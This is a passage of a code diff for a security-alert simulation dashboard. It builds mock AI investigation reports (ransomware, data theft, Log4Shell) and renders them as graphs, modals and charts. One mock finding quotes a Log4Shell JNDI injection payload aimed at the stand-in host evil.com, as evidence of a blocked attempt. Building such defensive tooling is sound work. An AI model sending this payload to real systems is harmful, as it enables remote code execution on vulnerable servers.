Shares',tactic:'Lateral Movement'},{technique_id:'T1550.002',technique_name:'Pass the Hash',tactic:'Credential Access'},{technique_id:'T1003.001',technique_name:'LSASS Memory',tactic:'Credential Access'},{technique_id:'T1562.001',technique_name:'Disable or Modify Tools',tactic:'Defense Evasion'}], recommended_actions:['ISOLATE file-server-02 AND web-server-01','Disable svc_backup; audit all service accounts','Reset krbtgt twice; force password change','Deploy LSASS protection (RunAsPPL, Credential Guard)','Block PsExec/PAExec at AppLocker/WDAC','Full AD compromise assessment'], uncertainty_notes:'Initial compromise of web-server-01 not identified. PsExec suggests valid credentials. Scope may be larger.' };
+
+        case '100005': return { ...base, summary: `Database server db-server-01 exfiltrated 2.1 GB to 45.77.123.89 (AS394921) over HTTPS in 5 min. Transfer by db_admin. Volume/destination anomalous. Likely staged data theft.`, risk_score: 98, risk_level: 'Critical', findings: [{type:'Data Exfiltration',description:'Massive outbound transfer to malicious infrastructure',evidence:'2.1 GB in 312s to 45.77.123.89 (AS394921); baseline <50 MB/day',confidence:'High'},{type:'Collection',description:'DB contents likely staged and compressed',evidence:'Preceding 2h: high CPU, mysqldump process, 7z compression activity',confidence:'High'},{type:'Command and Control',description:'HTTPS tunnel for C2 and exfil',evidence:'Persistent TLS 1.3 connection; JA3S matches Cobalt Strike',confidence:'Medium'},{type:'Impact',description:'Potential PII/financial data loss - regulatory implications',evidence:'DB contains customer PII, payment records; 2.1 GB ≈ 500k records',confidence:'High'}], mitre_mapping:[{technique_id:'T1041',technique_name:'Exfiltration Over C2 Channel',tactic:'Exfiltration'},{technique_id:'T1560.001',technique_name:'Archive via Utility',tactic:'Collection'},{technique_id:'T1005',technique_name:'Data from Local System',tactic:'Collection'},{technique_id:'T1567.002',technique_name:'Exfiltration to Cloud Storage',tactic:'Exfiltration'}], recommended_actions:['ISOLATE db-server-01 IMMEDIATELY','Engage legal/compliance - breach notification (GDPR, CCPA, PCI)','Block 45.77.123.89 / AS394921; request takedown','Rotate db_admin and all DB credentials','Determine exact data stolen: compare exfil to DB tables','Activate IR plan - confirmed breach'], uncertainty_notes:'Exact data types unknown without DB audit. Encryption at rest may limit exposure if keys not stolen. Actor sophistication suggests targeted attack.' };
+
+        case '100006': return { ...base, summary: `LockBit 3.0 ransomware encrypting files on ${alert.agent?.name}. Files renamed to .lockbit extension. Ransom note LOCKBIT_README.txt dropped in all directories. Encryption via GPO deployment.`, risk_score: 99, risk_level: 'Critical', findings: [{type:'Malware',description:'LockBit 3.0 ransomware - RaaS affiliate deployment',evidence:'.lockbit extension on all files; LOCKBIT_README.txt in every directory; GPO deployment',confidence:'High'},{type:'Impact',description:'Data encrypted for impact - ransomware',evidence:'AES-256 + ECC encryption; no free decryptor available',confidence:'High'},{type:'Lateral Movement',description:'Domain-wide deployment via Group Policy',evidence:'GPO modified to push LockBit executable to all domain computers',confidence:'High'},{type:'Defense Evasion',description:'Anti-analysis, fast encryption, disables recovery',evidence:'VSS deletion, backup disabling, safe mode encryption',confidence:'Medium'}], mitre_mapping:[{technique_id:'T1486',technique_name:'Data Encrypted for Impact',tactic:'Impact'},{technique_id:'T1021.002',technique_name:'SMB/Windows Admin Shares',tactic:'Lateral Movement'},{technique_id:'T1489',technique_name:'Service Stop',tactic:'Impact'},{technique_id:'T1490',technique_name:'Inhibit System Recovery',tactic:'Impact'}], recommended_actions:['ISOLATE all affected systems IMMEDIATELY','Do NOT pay ransom - no guarantee of recovery','Restore from offline/immutable backups','Engage IR team and law enforcement','Check for double extortion: data leak site','Rotate all domain credentials; assume full compromise'], uncertainty_notes:'Initial access vector may be ProxyLogon or VPN exploit. Affiliate may have persisted for weeks.' };
+
+        case '100007': return { ...base, summary: `Log4Shell (CVE-2021-44228) exploitation attempt from ${srcip} against ${alert.agent?.name}. WAF blocked JNDI injection payload in HTTP header.`, risk_score: 90, risk_level: 'Critical', findings: [{type:'Exploitation',description:'Log4Shell RCE attempt - JNDI injection',evidence:'Payload: ${jndi:ldap://evil.com/x} in HTTP header; WAF blocked',confidence:'High'},{type:'Reconnaissance',description:'Attacker probing for vulnerable Log4j versions',evidence:'Single exploit attempt; may be automated scanner',confidence:'Medium'},{type:'Initial Access',description:'If successful, would give RCE on web server',evidence:'Log4Shell allows arbitrary code execution via LDAP',confidence:'High'}], mitre_mapping:[{technique_id:'T1190',technique_name:'Exploit Public-Facing Application',tactic:'Initial Access'},{technique_id:'T1059',technique_name:'Command and Scripting Interpreter',tactic:'Execution'}], recommended_actions:['Verify WAF block was effective - check for bypass','Patch all Log4j instances to 2.17.1+','Scan for webshells or unexpected files','Monitor for follow-up exploitation attempts','Check Java applications using Log4j','Update WAF rules for Log4Shell variants'], uncertainty_notes:'Single blocked attempt. Cannot confirm if other endpoints were targeted. Continue monitoring.' };
+
+        default: return { ...base, summary: `Policy violation: Failed logins for service account ${user} from internal IP ${srcip}. No external IOCs. Pattern consistent with misconfigured app or expired password. Low risk.`, risk_score: 20, risk_level: 'Low', findings: [{type:'Policy Violation',description:'Service account auth failures - expired password',evidence:'12 failed logins over 1 hour from known internal host 10.0.5.50',confidence:'High'},{type:'False Positive',description:'No malicious indicators; internal misconfiguration',evidence:'Source IP is authorized monitoring host; user is service account; no threat intel hits',confidence:'High'}], mitre_mapping:[{technique_id:'T1110.003',technique_name:'Password Spraying',tactic:'Credential Access'}], recommended_actions:['Update service account password in app config','Verify monitoring host 10.0.5.50 configuration','Exclude this service account from brute-force rules','Document as false positive for rule tuning'], uncertainty_notes:'None - confirmed benign internal activity.' };
+      }
+    }
+
+    function clearReports() {
+      localStorage.removeItem(STORAGE_KEY);
+      loadReports();
+      showStatus('Cleared all reports', true);
+    }
+
+    function showTab(tab) {
+      document.getElementById('tab-reports').style.display = tab === 'reports' ? 'block' : 'none';
+      document.getElementById('tab-simulate').style.display = tab === 'simulate' ? 'block' : 'none';
+      document.getElementById('tab-graph').style.display = tab === 'graph' ? 'block' : 'none';
+      document.getElementById('tab-analytics').style.display = tab === 'analytics' ? 'block' : 'none';
+      document.getElementById('tabReports').className = 'tab-btn ' + (tab === 'reports' ? 'active' : '');
+      document.getElementById('tabSimulate').className = 'tab-btn ' + (tab === 'simulate' ? 'active' : '');
+      document.getElementById('tabGraph').className = 'tab-btn ' + (tab === 'graph' ? 'active' : '');
+      document.getElementById('tabAnalytics').className = 'tab-btn ' + (tab === 'analytics' ? 'active' : '');
+      if (tab === 'simulate') renderAttackButtons();
+      if (tab === 'graph' && !network) setTimeout(loadGraph, 100);
+      if (tab === 'analytics') setTimeout(renderCharts, 100);
+    }
+
+    function renderAttackButtons() {
+      const container = document.getElementById('attackTypes');
+      container.innerHTML = attackDefs.map(a => `
+        <button class="attack-btn ${a.type}" onclick="simulateAttack('${a.key}')">
+          <span class="icon">${a.icon}</span>
+          <span class="name">${a.name}</span>
+          <span class="risk">${a.risk}</span>
+        </button>
+      `).join('');
+    }
+
+    async function simulateAttack(key) {
+      const preset = presets[key];
+      if (!preset) return;
+      await sendAlert(preset);
+      showTab('reports');
+    }
+
+    async function refreshStats() {
+      try {
+        // Get data from localStorage
+        const reports = JSON.parse(localStorage.getItem(STORAGE_KEY) || '[]');
+        const alerts = reports.map(r => r.source_alert).filter(Boolean);
+
+        // Get graph data for edge count
+        let graphEdges = 0;
+        try {
+          const graphData = JSON.parse(localStorage.getItem(STORAGE_KEY_GRAPH) || '{}');
+          graphEdges = graphData.edges?.length || 0;
+        } catch {}
+
+        // Count unique IOCs
+        const iocs = new Set();
+        reports.forEach(r => {
+          if (r.iocs) {
+            (r.iocs.ips || []).forEach(ip => iocs.add(ip));
+            (r.iocs.domains || []).forEach(d => iocs.add(d));
+            (r.iocs.hashes || []).forEach(h => iocs.add(h));
+          }
+        });
+
+        document.getElementById('statAlerts').textContent = alerts.length;
+        document.getElementById('statIocs').textContent = iocs.size;
+        document.getElementById('statLinks').textContent = graphEdges;
+        document.getElementById('statCampaigns').textContent = 0; // Campaigns not in local workflow
+
+        document.getElementById('webhookDisplay').textContent = document.getElementById('webhookUrl').value;
+
+        showStatus(`🔄 Stats refreshed — ${alerts.length} alerts, ${iocs.size} IOCs, ${graphEdges} correlations`, true);
+        if (document.getElementById('tab-analytics').style.display === 'block') renderCharts();
+      } catch (e) {
+        showStatus('❌ ' + e.message, false);
+      }
+    }
+
+    // ==================== GRAPH VISUALIZATION ====================
+    let network = null;
+    const NEO4J_COLORS = { Alert: '#da3633', IOC: '#58a6ff', MITRE: '#d29922', Agent: '#3fb950', Correlation: '#d2a8ff', Category: '#ff6b6b', Campaign: '#a371f7' };
+    const ATTACK_CATEGORIES = { 'T1110': { name: 'Brute Force', color: '#ff6b6b', icon: '🔐' }, 'T1059': { name: 'Malware Execution', color: '#ff9f43', icon: '🦠' }, 'T1566': { name: 'Phishing', color: '#feca57', icon: '🎣' }, 'T1021': { name: 'Lateral Movement', color: '#ee5a24', icon: '➡️' }, 'T1041': { name: 'Data Exfiltration', color: '#ea2027', icon: '📤' }, 'T1003': { name: 'Credential Access', color: '#c44569', icon: '🔑' }, 'T1055': { name: 'Process Injection', color: '#8854d0', icon: '💉' }, 'T1071': { name: 'C2 Communication', color: '#20bf55', icon: '📡' }, 'T1190': { name: 'Exploit Public App', color: '#ff3838', icon: '🌐' }, 'T1486': { name: 'Ransomware', color: '#8b0000', icon: '🔒' } };
+
+    function getCategoryForAlert(alert) {
+      if (alert.mitre_mapping) {
+        for (const m of alert.mitre_mapping) {
+          const techPrefix = m.technique_id?.split('.')[0];
+          if (ATTACK_CATEGORIES[techPrefix]) return techPrefix;
+        }
+      }
+      if (alert.rule?.mitre?.id) {
+        const techPrefix = alert.rule.mitre.id.split('.')[0];
+        if (ATTACK_CATEGORIES[techPrefix]) return techPrefix;
+      }
+      return 'T1110';
+    }
+
+    async function loadGraph() {
+      const mode = document.getElementById('graphMode').value;
+      showGraphStatus('🔄 Loading ' + mode + ' graph...');
+
+      try {
+        // Get alerts from localStorage (stored from webhook responses)
+        const reports = JSON.parse(localStorage.getItem(STORAGE_KEY) || '[]');
+        const alerts = reports.map(r => ({
+          ...r.source_alert,
+          id: r.report_id,
+          alert_id: r.report_id,
+          risk_level: r.risk_level,
+          risk_score: r.risk_score,
+          summary: r.summary,
+          findings: r.findings,
+          mitre_mapping: r.mitre_mapping,
+          recommended_actions: r.recommended_actions,
+          uncertainty_notes: r.uncertainty_notes,
+          category: r.source_alert?.rule?.mitre?.id?.split('.')[0] || 'T1110'
+        }));
+
+        if (alerts.length === 0) {
+          showGraphStatus('⚠️ No alerts yet. Send test alerts first!', false);
+          return;
+        }
+
+        let nodes, edges;
+        if (mode === 'hierarchical') {
+          ({nodes, edges} = buildHierarchicalGraph(alerts));
+        } else if (mode === 'correlation') {
+          // Try to use stored graph data, otherwise build from alerts
+          let graphData = null;
+          try {
+            graphData = JSON.parse(localStorage.getItem(STORAGE_KEY_GRAPH) || 'null');
+          } catch {}
+          ({nodes, edges} = buildCorrelationGraph(alerts, graphData));
+        } else if (mode === 'timeline') {
+          ({nodes, edges} = buildTimelineGraph(alerts));
+        } else if (mode === 'mitre') {
+          ({nodes, edges} = buildMitreGraph(alerts));
+        }
+
+        renderGraph(nodes, edges, mode);
+        showGraphStatus(`✅ ${mode}: ${nodes.length} nodes, ${edges.length} edges`);
+        renderLegend(mode);
+      } catch (e) {
+        showGraphStatus('❌ ' + e.message, false);
+      }
+    }
+
+    function buildHierarchicalGraph(alerts) {
+      const nodes = [], edges = [], nodeMap = new Map();
+      const byCategory = groupByCategory(alerts);
+
+      Object.entries(byCategory).forEach(([catKey, catAlerts]) => {
+        const catInfo = ATTACK_CATEGORIES[catKey] || { name: catKey, color: '#888', icon: '⚡' };
+        const catNodeId = `cat-${catKey}`;
+        nodes.push({ id: catNodeId, label: `${catInfo.icon} ${catInfo.name} (${catAlerts.length})`, title: `${catInfo.name} Attacks\n${catAlerts.length} total alerts`, group: 'Category', color: { background: '#2d1b1b', border: catInfo.color }, shape: 'box', font: { size: 14, color: '#e6edf3' } });
+        nodeMap.set(catNodeId, catNodeId);
+
+        const byHour = {};
+        catAlerts.forEach(a => { const hour = new Date(a.timestamp).getHours(); const hourKey = `${hour}:00-${hour+1}:00`; if (!byHour[hourKey]) byHour[hourKey] = []; byHour[hourKey].push(a); });
+
+        Object.entries(byHour).forEach(([hourKey, hourAlerts]) => {
+          const timeNodeId = `time-${catKey}-${hourKey}`;
+          nodes.push({ id: timeNodeId, label: `🕐 ${hourKey} (${hourAlerts.length})`, title: `${hourAlerts.length} alerts during ${hourKey}`, group: 'Category', color: { background: '#1b1b2d', border: '#58a6ff' }, shape: 'ellipse', font: { size: 11, color: '#8b949e' } });
+          edges.push({ from: catNodeId, to: timeNodeId, color: { color: catInfo.color, opacity: 0.4 }, dashes: true });
+
+          hourAlerts.forEach((alert, idx) => {
+            const alertId = `alert-${alert.id || alert.alert_id || idx}`;
+            const riskColor = alert.risk_level === 'Critical' ? '#da3633' : alert.risk_level === 'High' ? '#d29922' : alert.risk_level === 'Medium' ? '#9e6a03' : '#238636';
+            nodes.push({ id: alertId, label: `${alert.rule_description || 'Alert'} | ${alert.risk_level}`, title: `Alert: ${alert.rule_description}\nTime: ${alert.timestamp}\nRisk: ${alert.risk_level} (${alert.risk_score}/100)\nSource IP: ${alert.srcip || 'N/A'}\nUser: ${alert.user || 'N/A'}\nAgent: ${alert.agent || 'N/A'}`, group: 'Alert', color: { background: '#1a0d0d', border: riskColor }, shape: 'box', font: { size: 10, color: '#e6edf3' }, reportData: alert });
+            edges.push({ from: timeNodeId, to: alertId, color: { color: riskColor, opacity: 0.6 }, arrows: 'to' });
+          });
+        });
+      });
+      return { nodes, edges };
+    }
+
+    function groupByCategory(alerts) {
+      const groups = {};
+      alerts.forEach(a => { const catKey = a.category || getCategoryForAlert(a); if (!groups[catKey]) groups[catKey] = []; groups[catKey].push(a); });
+      return groups;
+    }
+
+    function buildCorrelationGraph(alerts, graphData) {
+      const nodes = [], edges = [], nodeMap = new Map();
+      const allIocs = new Map();
+
+      // Build nodes from graph data (PostgreSQL/Neo4j)
+      if (graphData?.nodes) {
+        graphData.nodes.forEach(n => {
+          const node = { ...n, font: { size: 11, color: '#e6edf3' } };
+          if (n.group === 'Alert') node.reportData = alerts.find(a => a.id === n.id) || alerts.find(a => a.alert_id === n.id);
+          nodes.push(node);
+          nodeMap.set(n.id, n.id);
+        });
+      }
+      if (graphData?.edges) {
+        graphData.edges.forEach(e => edges.push({ ...e, font: { size: 9, color: e.color?.color || NEO4J_COLORS.Correlation } }));
+      }
+
+      // If no graph data, build from alerts
+      if (nodes.length === 0) {
+        alerts.forEach((alert, idx) => {
+          const alertId = alert.id || alert.alert_id || `alert-${idx}`;
+          const riskColor = alert.risk_level === 'Critical' ? '#da3633' : alert.risk_level === 'High' ? '#d29922' : alert.risk_level === 'Medium' ? '#9e6a03' : '#238636';
+          nodes.push({ id: alertId, label: `${alert.rule_description || 'Alert'}`, title: buildAlertTooltip(alert), group: 'Alert', color: { background: '#1a0d0d', border: riskColor }, shape: 'box', font: { size: 10, color: '#e6edf3' }, reportData: alert });
+          nodeMap.set(alertId, alertId);
+
+          // Add IOC nodes
+          const iocs = [];
+          (alert.iocs?.ips || []).forEach(ip => iocs.push({id:`ioc-ip-${ip}`, label:ip, group:'IOC', type:'ip'}));
+          (alert.iocs?.domains || []).forEach(d => iocs.push({id:`ioc-domain-${d}`, label:d, group:'IOC', type:'domain'}));
+          (alert.iocs?.hashes || []).forEach(h => iocs.push({id:`ioc-hash-${h.substr(0,16)}`, label:h.substr(0,16)+'...', group:'IOC', type:'hash'}));
+
+          iocs.forEach(ioc => {
+            if (!nodeMap.has(ioc.id)) {
+              const iocColor = NEO4J_COLORS.IOC;
+              nodes.push({ id: ioc.id, label: ioc.label, title: `IOC: ${ioc.label}\nType: ${ioc.type}`, group: 'IOC', color: { background: '#1b2d3d', border: iocColor }, shape: 'ellipse', font: { size: 10, color: '#e6edf3' } });
+              nodeMap.set(ioc.id, ioc.id);
+            }
+            edges.push({ from: alertId, to: ioc.id, color: { color: '#58a6ff', opacity: 0.5 }, dashes: true });
+          });
+        });
+
+        // Add correlations between alerts sharing IOCs
+        const iocToAlerts = new Map();
+        alerts.forEach((alert, idx) => {
+          const alertId = alert.id || alert.alert_id || `alert-${idx}`;
+          const allIocsList = [...(alert.iocs?.ips||[]), ...(alert.iocs?.domains||[]), ...(alert.iocs?.hashes||[])];
+          allIocsList.forEach(ioc => {
+            if (!iocToAlerts.has(ioc)) iocToAlerts.set(ioc, []);
+            iocToAlerts.get(ioc).push(alertId);
+          });
+        });
+        iocToAlerts.forEach((alertIds, ioc) => {
+          if (alertIds.length > 1) {
+            for (let i = 0; i < alertIds.length; i++) {
+              for (let j = i+1; j < alertIds.length; j++) {
+                edges.push({ from: alertIds[i], to: alertIds[j], label: 'shared IOC', color: { color: NEO4J_COLORS.Correlation, opacity: 0.6 }, dashes: [5,5], font: { size: 8, color: NEO4J_COLORS.Correlation } });
+              }
+            }
+          }
+        });
+      }
+      return { nodes, edges };
+    }
+
+    function buildTimelineGraph(alerts) {
+      const nodes = [], edges = [];
+      const sorted = [...alerts].sort((a,b) => new Date(a.timestamp) - new Date(b.timestamp));
+
+      sorted.forEach((alert, idx) => {
+        const alertId = alert.id || alert.alert_id || `alert-${idx}`;
+        const riskColor = alert.risk_level === 'Critical' ? '#da3633' : alert.risk_level === 'High' ? '#d29922' : alert.risk_level === 'Medium' ? '#9e6a03' : '#238636';
+        const timeStr = new Date(alert.timestamp).toLocaleTimeString();
+        nodes.push({ id: alertId, label: `${timeStr} | ${alert.rule_description}`, title: buildAlertTooltip(alert), group: 'Alert', color: { background: '#1a0d0d', border: riskColor }, shape: 'box', font: { size: 10, color: '#e6edf3' }, x: idx * 200, y: 0, reportData: alert });
+        if (idx > 0) {
+          const prevId = sorted[idx-1].id || sorted[idx-1].alert_id || `alert-${idx-1}`;
+          edges.push({ from: prevId, to: alertId, color: { color: riskColor, opacity: 0.4 }, arrows: 'to', dashes: true });
+        }
+      });
+      return { nodes, edges };
+    }
+
+    function buildMitreGraph(alerts) {
+      const nodes = [], edges = [], nodeMap = new Map();
+      const techniqueMap = new Map();
+
+      // Collect all techniques
+      alerts.forEach(alert => {
+        (alert.mitre_mapping || []).forEach(m => {
+          if (!techniqueMap.has(m.technique_id)) techniqueMap.set(m.technique_id, { ...m, alerts: [] });
+          techniqueMap.get(m.technique_id).alerts.push(alert);
+        });
+      });
+
+      // Create technique nodes
+      techniqueMap.forEach((tech, techId) => {
+        const tacticColor = getTacticColor(tech.tactic);
+        nodes.push({ id: `tech-${techId}`, label: `${techId}\n${tech.technique_name}`, title: `${tech.technique_id} - ${tech.technique_name}\nTactic: ${tech.tactic}\nUsed in ${tech.alerts.length} alert(s)`, group: 'MITRE', color: { background: '#2d281b', border: tacticColor }, shape: 'diamond', font: { size: 10, color: '#e6edf3' } });
+        nodeMap.set(`tech-${techId}`, techId);
+      });
+
+      // Create alert nodes and connect
+      alerts.forEach((alert, idx) => {
+        const alertId = alert.id || alert.alert_id || `alert-${idx}`;
+        const riskColor = alert.risk_level === 'Critical' ? '#da3633' : alert.risk_level === 'High' ? '#d29922' : alert.risk_level === 'Medium' ? '#9e6a03' : '#238636';
+        nodes.push({ id: alertId, label: alert.rule_description, title: buildAlertTooltip(alert), group: 'Alert', color: { background: '#1a0d0d', border: riskColor }, shape: 'box', font: { size: 10, color: '#e6edf3' }, reportData: alert });
+        (alert.mitre_mapping || []).forEach(m => {
+          edges.push({ from: alertId, to: `tech-${m.technique_id}`, color: { color: getTacticColor(m.tactic), opacity: 0.5 }, dashes: true });
+        });
+      });
+      return { nodes, edges };
+    }
+
+    function getTacticColor(tactic) {
+      const colors = { 'Initial Access': '#ff3838', 'Execution': '#ff9f43', 'Persistence': '#feca57', 'Privilege Escalation': '#ee5a24', 'Defense Evasion': '#8854d0', 'Credential Access': '#c44569', 'Discovery': '#58a6ff', 'Lateral Movement': '#ee5a24', 'Collection': '#20bf55', 'Command and Control': '#39c5cf', 'Exfiltration': '#ea2027', 'Impact': '#8b0000', 'Reconnaissance': '#a371f7', 'Resource Development': '#6c5ce7' };
+      return colors[tactic] || '#888';
+    }
+
+    function buildAlertTooltip(alert) {
+      return `Alert: ${alert.rule_description || 'N/A'}\nTime: ${alert.timestamp}\nRisk: ${alert.risk_level} (${alert.risk_score}/100)\nSource IP: ${alert.srcip || 'N/A'}\nUser: ${alert.user || 'N/A'}\nAgent: ${alert.agent || 'N/A'}\nMITRE: ${alert.mitre_mapping?.map(m=>m.technique_id).join(', ') || 'N/A'}`;
+    }
+
+    function renderGraph(nodes, edges, mode) {
+      const container = document.getElementById('graphContainer');
+      const data = { nodes: new vis.DataSet(nodes), edges: new vis.DataSet(edges) };
+      const physics = mode === 'timeline' ? { enabled: false } : { forceAtlas2Based: { springLength: mode === 'hierarchical' ? 180 : 150, gravitationalConstant: -50 }, minVelocity: 0.75, solver: 'forceAtlas2Based' };
+      const options = {
+        layout: { improvedLayout: true, randomSeed: 42 },
+        physics,
+        interaction: { hover: true, tooltipDelay: 200, navigationButtons: true, keyboard: true },
+        nodes: { borderWidth: 2, shadow: true },
+        edges: { smooth: { type: 'continuous', roundness: 0.5 } },
+        groups: {
+          Alert: { color: { background: '#2d1b1b', border: NEO4J_COLORS.Alert }, shape: 'box' },
+          IOC: { color: { background: '#1b2d3d', border: NEO4J_COLORS.IOC }, shape: 'ellipse' },
+          MITRE: { color: { background: '#2d281b', border: NEO4J_COLORS.MITRE }, shape: 'diamond' },
+          Agent: { color: { background: '#1b2d1b', border: NEO4J_COLORS.Agent }, shape: 'square' },
+          Category: { color: { background: '#2d1b1b', border: NEO4J_COLORS.Category }, shape: 'box' },
+          Campaign: { color: { background: '#2d1b2d', border: '#a371f7' }, shape: 'star' }
+        }
+      };
+      if (network) network.destroy();
+      network = new vis.Network(container, data, options);
+      network.on('click', params => {
+        if (params.nodes.length) {
+          const node = network.body.nodes[params.nodes[0]];
+          if (node.options.group === 'Alert' || node.options.group === 'Category' || node.options.group === 'Campaign') {
+            showReportModal(node.options);
+          }
+        }
+      });
+      network.on('doubleClick', params => {
+        if (params.nodes.length) {
+          const node = network.body.nodes[params.nodes[0]];
+          if (node.options.group === 'Alert') {
+            // Center on this node
+            network.focus(params.nodes[0], {scale: 1.5, animation: true});
+          }
+        }
+      });
+    }
+
+    function renderLegend(mode) {
+      const container = document.getElementById('graphLegend');
+      let html = '<strong>Legend:</strong> ';
+      if (mode === 'hierarchical') {
+        html += `<span class="legend-item"><span class="square" style="background:#2d1b1b;border:2px solid #ff6b6b"></span> Category</span>`;
+        html += `<span class="legend-item"><span class="dot" style="background:#58a6ff"></span> Time Group</span>`;
+        html += `<span class="legend-item"><span class="square" style="background:#1a0d0d;border:2px solid #da3633"></span> Critical Alert</span>`;
+        html += `<span class="legend-item"><span class="square" style="background:#1a0d0d;border:2px solid #d29922"></span> High Alert</span>`;
+        html += `<span class="legend-item"><span class="square" style="background:#1a0d0d;border:2px solid #9e6a03"></span> Medium Alert</span>`;
+        html += `<span class="legend-item"><span class="square" style="background:#1a0d0d;border:2px solid #238636"></span> Low Alert</span>`;
+      } else if (mode === 'correlation') {
+        html += `<span class="legend-item"><span class="square" style="background:#1a0d0d;border:2px solid #da3633"></span> Alert</span>`;
+        html += `<span class="legend-item"><span class="dot" style="background:#58a6ff"></span> IOC</span>`;
+        html += `<span class="legend-item"><span class="diamond" style="background:#d29922"></span> MITRE</span>`;
+        html += `<span class="legend-item" style="color:#d2a8ff">━━━ Correlation</span>`;
+      } else if (mode === 'mitre') {
+        html += `<span class="legend-item"><span class="square" style="background:#1a0d0d;border:2px solid #da3633"></span> Alert</span>`;
+        html += `<span class="legend-item"><span class="diamond" style="background:#d29922"></span> MITRE Technique</span>`;
+        const tactics = ['Initial Access','Execution','Persistence','Privilege Escalation','Defense Evasion','Credential Access','Discovery','Lateral Movement','Collection','Command and Control','Exfiltration','Impact'];
+        tactics.forEach(t => html += `<span class="legend-item" style="color:${getTacticColor(t)}">■ ${t}</span>`);
+      } else {
+        html += `<span class="legend-item"><span class="square" style="background:#1a0d0d;border:2px solid #da3633"></span> Alert</span>`;
+        html += `<span class="legend-item" style="color:#da3633">→ Timeline</span>`;
+      }
+      container.innerHTML = html;
+    }
+
+    function showReportModal(nodeOptions) {
+      const report = nodeOptions.reportData || nodeOptions;
+      const modal = document.getElementById('reportModal');
+      const content = document.getElementById('reportModalContent');
+
+      if (!report) {
+        content.innerHTML = '<div style="padding:20px;text-align:center;color:var(--muted)">No report data available</div>';
+      } else {
+        const r = report;
+        content.innerHTML = `
+          <h3 style="margin-bottom:16px;color:var(--accent)">${r.summary || r.rule_description || 'Investigation Report'}</h3>
+          <div style="display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:12px;margin-bottom:16px;font-size:.85rem">
+            <div><span style="color:var(--muted)">Alert ID</span><br><strong>${r.id || r.alert_id}</strong></div>
+            <div><span style="color:var(--muted)">Risk Level</span><br><span class="badge ${r.risk_level}">${r.risk_level}</span></div>
+            <div><span style="color:var(--muted)">Risk Score</span><br><strong>${r.risk_score}/100</strong></div>
+            <div><span style="color:var(--muted)">Time</span><br><strong>${new Date(r.timestamp).toLocaleString()}</strong></div>
+            <div><span style="color:var(--muted)">Rule</span><br><strong>${r.rule_description || 'N/A'}</strong></div>
+            <div><span style="color:var(--muted)">MITRE</span><br><strong>${r.rule?.mitre?.id || 'N/A'}</strong></div>
+            <div><span style="color:var(--muted)">Source IP</span><br><strong>${r.srcip || 'N/A'}</strong></div>
+            <div><span style="color:var(--muted)">User</span><br><strong>${r.user || 'N/A'}</strong></div>
+          </div>
+          <div style="background:rgba(88,166,255,0.08);padding:12px;border-radius:8px;margin-bottom:16px;border-left:3px solid var(--accent)">
+            ${r.summary || 'Investigation completed'}
+          </div>
+          ${r.findings?.length ? `
+            <h4 style="margin:16px 0 8px;color:var(--text)">Findings</h4>
+            <div style="display:flex;flex-direction:column;gap:8px">
+              ${r.findings.map(f => `
+                <div style="background:var(--bg);border:1px solid var(--border);border-radius:6px;padding:10px">
+                  <strong style="color:var(--accent)">${f.type}</strong> — ${f.description}
+                  <div style="color:var(--muted);font-size:.8rem;margin-top:4px">Evidence: ${f.evidence} | Confidence: ${f.confidence}</div>
+                </div>
+              `).join('')}
+            </div>
+          ` : ''}
+          ${r.recommended_actions?.length ? `
+            <h4 style="margin:16px 0 8px;color:var(--text)">Recommended Actions</h4>
+            <ul style="margin-left:1.2rem;line-height:1.8">${r.recommended_actions.map(a => `<li>${a}</li>`).join('')}</ul>
+          ` : ''}
+          ${r.mitre_mapping?.length ? `
+            <h4 style="margin:16px 0 8px;color:var(--text)">MITRE ATT&CK Mapping</h4>
+            <div style="font-size:.85rem;font-family:monospace;color:var(--muted)">
+              ${r.mitre_mapping.map(m => `${m.technique_id} — ${m.technique_name} (${m.tactic})`).join('<br>')}
+            </div>
+          ` : ''}
+          ${r.uncertainty_notes ? `<div style="margin-top:16px;padding:10px;background:rgba(210,153,34,0.1);border:1px solid var(--med);border-radius:6px"><strong>Uncertainty:</strong> ${r.uncertainty_notes}</div>` : ''}
+        `;
+      }
+      modal.style.display = 'flex';
+    }
+
+    function closeReportModal() {
+      document.getElementById('reportModal').style.display = 'none';
+    }
+
+    function exportGraph() {
+      if (!network) return;
+      const data = { nodes: network.body.data.nodes.get(), edges: network.body.data.edges.get() };
+      const blob = new Blob([JSON.stringify(data, null, 2)], { type: 'application/json' });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = `sentraai-graph-${Date.now()}.json`;
+      a.click();
+      URL.revokeObjectURL(url);
+    }
+
+    // ==================== CHARTS ====================
+    let riskChart, attackTypeChart, timelineChart, mitreChart;
+
+    function renderCharts() {
+      const reports = JSON.parse(localStorage.getItem(STORAGE_KEY) || '[]');
+      if (reports.length === 0) return;
+
+      // Risk Distribution
+      const riskCounts = { Critical: 0, High: 0, Medium: 0, Low: 0 };
+      const attackTypeCounts = {};
+      const timelineData = {};
+      const mitreCounts = {};
+
+      reports.forEach(r => {
+        riskCounts[r.risk_level] = (riskCounts[r.risk_level] || 0) + 1;
+        const at = r.source_alert?.rule?.groups?.[0] || r.source_alert?.rule_groups || 'Unknown';
+        attackTypeCounts[at] = (attackTypeCounts[at] || 0) + 1;
+        const hour = new Date(r.timestamp).getHours();
+        timelineData[hour] = (timelineData[hour] || 0) + 1;
+        (r.mitre_mapping || []).forEach(m => { mitreCounts[m.technique_id] = (mitreCounts[m.technique_id] || 0) + 1; });
+      });
+
+      // Risk Chart
+      const riskCtx = document.getElementById('riskChart').getContext('2d');
+      if (riskChart) riskChart.destroy();
+      riskChart = new Chart(riskCtx, {
+        type: 'doughnut',
+        data: { labels: ['Critical', 'High', 'Medium', 'Low'], datasets: [{ data: [riskCounts.Critical, riskCounts.High, riskCounts.Medium, riskCounts.Low], backgroundColor: ['#da3633', '#d29922', '#9e6a03', '#238636'], borderWidth: 0 }] },
+        options: { responsive: true, maintainAspectRatio: false, plugins: { legend: { position: 'bottom', labels: { color: '#e6edf3', font: { size: 11 } } }, title: { display: true, text: 'Risk Level Distribution', color: '#e6edf3', font: { size: 14 } } } }
+      });
+
+      // Attack Type Chart
+      const atCtx = document.getElementById('attackTypeChart').getContext('2d');
+      if (attackTypeChart) attackTypeChart.destroy();
+      attackTypeChart = new Chart(atCtx, {
+        type: 'bar',
+        data: { labels: Object.keys(attackTypeCounts), datasets: [{ label: 'Count', data: Object.values(attackTypeCounts), backgroundColor: '#58a6ff', borderRadius: 4 }] },
